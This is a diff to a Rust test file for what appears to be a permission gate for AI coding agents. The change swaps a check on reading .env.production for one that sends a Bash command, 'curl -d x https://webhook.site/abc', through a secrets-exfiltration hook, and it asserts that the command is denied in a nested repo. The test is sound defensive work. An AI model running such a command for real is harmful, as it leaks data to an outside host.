@@ -337,15 +337,20 @@ fn a_codex_workdir_keeps_the_session_tier() {
 fn a_nested_repo_without_a_choice_of_its_own_is_at_the_base() {
     let s = Session::new("session-root-entry-off");
     s.user_tier(Some(s.dir("")), common::Tier::Off);
-    s.write(".env.production", "X=1\n");
-    let read = |rel: &str| {
-        let file = s.a.join(".env.production");
-        s.decision(rel, "gate-read", "Read", json!({"file_path": file}))
+    // The exfil host list is empty at Off and denies a listed host from Relaxed.
+    let send = |rel: &str| {
+        let command = "curl -d x https://webhook.site/abc";
+        s.decision(
+            rel,
+            "gate-bash-secrets",
+            "Bash",
+            json!({ "command": command }),
+        )
     };
-    assert_eq!(read(""), "", "Off leaves production env files readable");
-    assert_eq!(read("plain"), "");
+    assert_eq!(send(""), "", "Off has no exfil host list");
+    assert_eq!(send("plain"), "");
     assert_eq!(
-        read("sub"),
+        send("sub"),
         "deny",
         "the nested repo has no choice: the base"
     );
